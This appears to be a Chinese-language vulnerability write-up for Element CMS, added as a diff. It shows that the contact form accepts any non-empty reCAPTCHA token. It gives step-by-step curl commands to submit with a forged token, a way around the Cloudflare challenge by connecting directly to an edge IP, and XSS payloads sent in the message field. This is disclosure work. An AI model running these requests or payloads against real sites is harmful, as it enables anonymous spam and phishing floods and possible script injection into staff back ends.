@@ -1,0 +1,71 @@
+# Element CMS 前台联系表单 reCAPTCHA 存在性校验缺陷（匿名无限制提交）
+
+## 前置
+- 目标站为 Element CMS（响应头 `x-powered-by: Element`），前台有 `/contact/` ajax 表单。
+- 无需账号/Cookie/有效 captcha；只需任意非空 `_grct` 字符串。
+- 本机若有代理，全部请求加 `--noproxy '*'`，否则会被拉去 Cloudflare 挑战；也可直连 CloudFront 边缘：`--resolve <domain>:443:<CF_EDGE_IP>`。
+
+## 1. 探入口（取字段名 / hidden form 值 / 前端 token 字段）
+```bash
+curl -sS https://<TARGET>/contact/ | grep -Ei 'ajax-form|get-in-touch|_grct|grecaptcha'
+```
+期望：HTTP 200，页面含
+- `<form action="./" method="post" class="ajax-form">`
+- hidden `form=get-in-touch`
+- 字段 `name` / `email` / `message`
+- 前端 `grecaptcha.execute(<SITE_KEY>, ...)` 把 token 写进 `_grct` 后 JSON POST 回 `/contact/`
+
+## 2. 绕过提交（任意伪造 token）
+```bash
+curl -sS -i -H 'Content-Type: application/json' \
+  --data '{"form":"get-in-touch","name":"n","email":"a@b.com","message":"m","_grct":"dummy"}' \
+  https://<TARGET>/contact/
+```
+成功判据：
+```
+HTTP/2 200
+content-type: application/json
+{"status":"success"}
+```
+`_grct` 依次换成 `x1` / `x2` / `dummy` 均应一致成功。
+
+## 3. 对照实验（证明是「存在性校验」而非 siteverify）
+| 变体 | 响应 |
+|---|---|
+| `_grct` 缺失或 `""` | `{"error":"reCAPTCHA token is missing.","status":"error"}` |
+| `_grct: ["x"]`（数组） | `{"status":"success"}` |
+| `{"form":"whatever", ...}` | `{"error":"Form is undefined.","status":"error"}` |
+| `email: "not-an-email"` | `{"error":"\"not-an-email\" is not a valid email address.","status":"error"}` |
+
+同站真校验对照（排除“设计如此”）：
+```bash
+# 真校验 A
+curl -sS -H 'Content-Type: application/json' --data '{}' https://<TARGET>/subscribe/
+# => {"status":"error","error":"Please complete the captcha to proceed."}
+
+# 真校验 B
+curl -sS -H 'Content-Type: application/json' \
+  --data '{"__reCaptchaTokenV3":"x"}' https://<TARGET>/user/api/signup_active
+# => {"status":"fail","error":"reCaptchaV3Failed"}
+```
+只有 `/contact/` 放行任意字符串 → 实现缺陷。
+
+## 4. 内容可控性（可选放大）
+```bash
+curl -sS -H 'Content-Type: application/json' \
+  --data '{"form":"get-in-touch","name":"<b>n</b>","email":"a@b.com","message":"<script>alert(document.domain)</script> <img src=x onerror=alert(1)>","_grct":"z"}' \
+  https://<TARGET>/contact/
+# => 200 {"status":"success"}；4000 字符长文本同样 success
+```
+- Cloudflare 不拦截 JSON body 中的 HTML/script。
+- 公开页（如 `/search`）不检索提交内容，成功页为前端静态文案，故**存储型渲染未坐实**；若要证明存储型 XSS，需另找内部后台/邮件模板/工单列表等读面。
+
+## 失败常见原因
+- `Form is undefined.` → `form` 值不在白名单（此站为 `get-in-touch`）。
+- `reCAPTCHA token is missing.` → `_grct` 未带或为空字符串。
+- 403 / "Just a moment..." → 本机代理或 Cloudflare 挑战；加 `--noproxy '*'`，或直连 CloudFront 边缘 IP。
+- 200 但非 JSON → Host/SNI/路径不对，被前置 CDN 或静态页接管。
+
+## 影响
+- 匿名无限制提交任意内容（垃圾/钓鱼消息洪泛、写入内部工单系统）。
+- 若内部后台或通知邮件未转义，可升级为存储型 HTML/脚本注入（需内部读面确认，本项目未坐实）。
